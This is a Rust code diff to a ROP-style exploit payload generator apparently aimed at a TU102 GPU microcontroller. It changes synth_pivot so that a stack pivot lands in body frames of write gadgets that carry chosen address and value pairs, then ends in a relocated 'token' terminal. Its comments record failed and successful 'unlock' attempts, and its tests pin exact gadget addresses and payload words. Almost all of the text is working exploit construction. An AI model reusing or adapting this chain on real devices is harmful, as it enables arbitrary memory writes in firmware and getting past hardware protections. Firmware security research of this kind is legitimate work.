@@ -262,6 +262,11 @@ struct BodyLayout {
     stride: u32,
 }
 
+fn read_word(p: &[u8], dmem: u32) -> u32 {
+    let off = (dmem - 0x600) as usize;
+    u32::from_le_bytes(p[off..off + 4].try_into().unwrap())
+}
+
 fn body_layout(geo: &Geometry, plan: &PivotPlan, writes: &[(u32, u32)]) -> BodyLayout {
     assert!(plan.split >= 1, "pivot split must be >= 1 (live frame is a write)");
     assert!(
@@ -277,9 +282,10 @@ fn body_layout(geo: &Geometry, plan: &PivotPlan, writes: &[(u32, u32)]) -> BodyL
         as u32;
     let base = landing + 4;
     let stride = (4 * (plan.body_regs as i64 + 1) + plan.body_imm as i64 + 4) as u32;
-    // body frames + the park carrier must stay inside the DMA-covered body,
-    // clear of the window/tail and the known live low-DMEM areas
-    let end = base + ((writes.len() - plan.split) as u32) * stride + stride;
+    // body frames + token carrier + the relocated tail copy (0x70 bytes)
+    // must stay inside the DMA-covered body, clear of the window/tail and
+    // the known live low-DMEM areas
+    let end = base + ((writes.len() - plan.split) as u32 + 1) * stride + 0x70;
     assert!(
         landing >= 0x1800 && end <= 0xFF30,
         "body frames [{base:#x}..{end:#x}) outside the usable body 0x1800..0xFF30 - \
@@ -292,15 +298,32 @@ fn body_layout(geo: &Geometry, plan: &PivotPlan, writes: &[(u32, u32)]) -> BodyL
 
 /// Synthesize the pivot payload: the stock window shape for writes[..split]
 /// (live frame + chain frames, last pc slot = the pivot gadget), body
-/// frames for writes[split..] laid at the landing, ending in a park frame.
-/// The stock tail block is still written (its words are the pivot pops'
-/// register sources; unreached otherwise).
+/// frames for writes[split..] laid at the landing, then the STOCK terminal:
+/// a token-carrier frame (r0 slot = 0, pc slot = the stock token gadget)
+/// followed by a copy of the stock tail block at the token's sp - the
+/// cascade is sp-relative data, so the stock teardown/token/tail terminal
+/// replays verbatim from the body.
+///
+/// (Field lesson, attempts 1-2: the previous revision ended the body in a
+/// park carrier - the park gadget's stream is NOT the stock terminal; the
+/// stock walk terminates via the token+tail flow into the INV_INS@0x100
+/// self-destruct halt, and a park self-loop simply never halts. Both
+/// attempts timed out with the halt poll for exactly that reason; the
+/// stock baseline (attempt 3) unlocked with the sampler's dma_landed=false
+/// verdict identical to both failures - the sampler is a documented
+/// false-negative, not a stall indicator.)
 pub fn synth_pivot(writes: &[(u32, u32)], geo: &Geometry, plan: &PivotPlan) -> Vec<u8> {
     let body = body_layout(geo, plan, writes);
     // reuse the stock window shape for writes[..split]: synth() puts the
     // live frame, the chain frames, the tail block and the token patch —
     // the token patch is overwritten below with the pivot gadget.
     let mut p = synth(&writes[..plan.split], geo);
+    // snapshot the stock tail words BEFORE the put closure captures p
+    // mutably - the relocated terminal replays this copy sp-relative
+    let mut tail_words = [0u32; 0x70 / 4];
+    for (k, w) in tail_words.iter_mut().enumerate() {
+        *w = read_word(&p, geo.tail_base + k as u32 * 4);
+    }
     let mut put = |dmem: u32, v: u32| {
         let off = (dmem - geo.copy_base) as usize;
         assert!(off + 4 <= geo.payload_size, "put {dmem:#x} outside the image");
@@ -318,7 +341,7 @@ pub fn synth_pivot(writes: &[(u32, u32)], geo: &Geometry, plan: &PivotPlan) -> V
     put(body.landing, plan.body_epilogue);
 
     // body frames: frame i carries writes[split + i]'s operands and
-    // gad_write; the frame after the last write carries park
+    // gad_write
     for (i, w) in writes[plan.split..].iter().enumerate() {
         let b = body.base + (i as u32) * body.stride;
         put(b, geo.guard);
@@ -326,9 +349,18 @@ pub fn synth_pivot(writes: &[(u32, u32)], geo: &Geometry, plan: &PivotPlan) -> V
         put(b + 0xC, w.0);
         put(b + 0x14, geo.gad_write);
     }
-    let park_frame = body.base + ((writes.len() - plan.split) as u32) * body.stride;
-    put(park_frame, geo.guard);
-    put(park_frame + 0x14, geo.gad_park);
+    // the stock terminal, relocated: a token-carrier frame in the stock
+    // last-frame shape ([C] = 0, pc slot = the token gadget) plus a copy
+    // of the stock tail block at the token's sp - the cascade consumes it
+    // sp-relative and the flow terminates exactly as the stock walk does
+    let token_frame = body.base + ((writes.len() - plan.split) as u32) * body.stride;
+    put(token_frame, geo.guard);
+    put(token_frame + 0xC, 0);
+    put(token_frame + 0x14, geo.gad_token);
+    let tail_copy = token_frame + geo.stride;
+    for (k, v) in tail_words.iter().enumerate() {
+        put(tail_copy + k as u32 * 4, *v);
+    }
 
     p
 }
@@ -618,7 +650,9 @@ mod tests {
     fn pivot_layout_split1_matches_the_frame_arithmetic() {
         // docs/pivot-research.md section 3: window keeps write #0, the exit
         // frame's pc slot carries the pivot gadget, the body re-provides
-        // write #1's operands (the pivot pops clobber r0..rN) and parks.
+        // write #1's operands (the pivot pops clobber r0..rN), and the body
+        // ends in the STOCK terminal relocated: token-carrier frame + tail
+        // copy (field lesson attempts 1-2: a park carrier never halts).
         let writes = vec![(0x0040_9650u32, 0xffff_ffffu32), (0x001f_a828u32, 0u32)];
         let geo = Geometry::tu102();
         let plan = PivotPlan::tu102_default(1);
@@ -634,7 +668,6 @@ mod tests {
         assert_eq!(word(0xFF4C), 0x10B9); // stock write gadget
         // ...frame0 keeps its shape but its pc slot = the pivot gadget
         assert_eq!(word(0xFF50), 0x6140);
-        assert_eq!(word(0xFF5C), 0); // stock last-frame addr-slot zero
         assert_eq!(word(0xFF64), 0x0008_3DA); // pivot (token replaced)
         // landing: sp at pivot 0xFF68 + 36 pops - 0x4100 = 0xBE8C
         assert_eq!(word(0xBE8C), 0x0000_B99); // body epilogue
@@ -643,10 +676,15 @@ mod tests {
         assert_eq!(word(0xBE98), 0); // w1 value
         assert_eq!(word(0xBE9C), 0x001f_a828); // w1 addr
         assert_eq!(word(0xBEA4), 0x10B9); // write gadget
-        // the frame after the last write parks the walk
-        assert_eq!(word(0xBEA8), 0x6140);
-        assert_eq!(word(0xBEBC), 0x7EA4); // park
-        // the tail block stays (its first words are the pivot pops' sources)
+        // token carrier in the stock last-frame shape, then the tail copy
+        assert_eq!(word(0xBEA8), 0x6140); // guard
+        assert_eq!(word(0xBEB4), 0); // r0 slot zero (stock last-frame form)
+        assert_eq!(word(0xBEBc), 0x0000_CBD); // stock token gadget
+        // tail copy at the token's sp (0xBEC0), byte-equal to the stock tail
+        assert_eq!(word(0xBEC0), 1); // b00
+        assert_eq!(word(0xBEC8), 0x8E18); // b08
+        assert_eq!(word(0xBF2C), 0x7EA4); // b6c
+        // the stock tail block at 0xFF80 also stays (pivot pops' sources)
         assert_eq!(word(0xFF80), 1);
         assert_eq!(word(0xFF8C), 0);
     }
